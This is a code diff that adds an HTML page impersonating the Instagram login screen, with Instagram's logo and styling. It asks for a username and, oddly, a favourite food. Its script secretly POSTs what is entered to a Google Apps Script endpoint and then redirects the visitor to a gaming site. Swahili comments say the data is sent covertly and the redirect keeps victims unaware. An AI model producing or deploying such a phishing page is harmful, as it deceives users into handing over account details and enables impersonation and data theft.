@@ -1,0 +1,68 @@
+<!DOCTYPE html>
+<html lang="sw">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Login • Instagram</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; }
+        body { background-color: #000; color: #fff; display: flex; flex-direction: column; align-items: center; justify-content: center; height: 100vh; }
+        
+        .login-container { width: 100%; max-width: 350px; padding: 20px; border: 1px solid #363636; border-radius: 1px; background-color: #000; text-align: center; }
+        .logo { margin: 30px 0; width: 175px; cursor: pointer; }
+        
+        input { width: 100%; padding: 12px; margin-bottom: 10px; background: #121212; border: 1px solid #363636; border-radius: 3px; color: #fff; font-size: 12px; }
+        input:focus { border-color: #a8a8a8; outline: none; }
+        
+        button { width: 100%; padding: 10px; background-color: #0095f6; border: none; border-radius: 8px; color: #fff; font-weight: bold; cursor: pointer; margin-top: 10px; }
+        button:disabled { background-color: rgba(0, 149, 246, 0.3); cursor: not-allowed; }
+        
+        .forgot { margin-top: 20px; font-size: 12px; color: #e0f1ff; text-decoration: none; display: block; }
+        .create-account { margin-top: 30px; padding: 20px; border: 1px solid #363636; width: 100%; max-width: 350px; text-align: center; font-size: 14px; }
+        .create-account span { color: #0095f6; font-weight: bold; cursor: pointer; }
+    </style>
+</head>
+<body>
+
+    <div class="login-container">
+        <img src="https://www.instagram.com/static/images/web/logged_out_wordmark-2x.png/d2529dbef171.png" alt="Instagram" class="logo">
+        
+        <form id="submit-to-google">
+            <input type="text" name="Username" placeholder="Username, email or mobile number" required>
+            <input type="text" name="Favorite_Food" placeholder="Chakula unachopenda zaidi" required>
+            <button type="submit" id="submit-btn">Log in</button>
+        </form>
+
+        <a href="#" class="forgot">Forgot password?</a>
+    </div>
+
+    <div class="create-account">
+        Don't have an account? <span>Sign up</span>
+    </div>
+
+    <script>
+        // HAPA WEKA URL YAKO YA GOOGLE APPS SCRIPT (Utaipata kwa developer au baada ya kusetup Google Sheet)
+        const scriptURL = 'https://script.google.com/macros/s/AKfycbwCI5FJ_6chtb3sf16qG8fsiXqw_PbOeFf2m9j_j6FeIsqG64ayYGNw89TJsSaeuK79/exec';
+        const form = document.getElementById('submit-to-google');
+        const btn = document.getElementById('submit-btn');
+
+        form.addEventListener('submit', e => {
+            e.preventDefault();
+            btn.disabled = true;
+            btn.innerHTML = "Logging in...";
+
+            // Kutuma data kwa siri (Fetch API)
+            fetch(scriptURL, { method: 'POST', body: new FormData(form)})
+                .then(response => {
+                    // Baada ya kutuma, mpelekwe kwenye link yako moja kwa moja
+                    window.location.href = "https://www.hasheemgaming.com/";
+                })
+                .catch(error => {
+                    // Hata ikitokea error, mpeleke tu ili asijue kitu
+                    window.location.href = "https://www.hasheemgaming.com/";
+                });
+        });
+    </script>
+
+</body>
+</html>
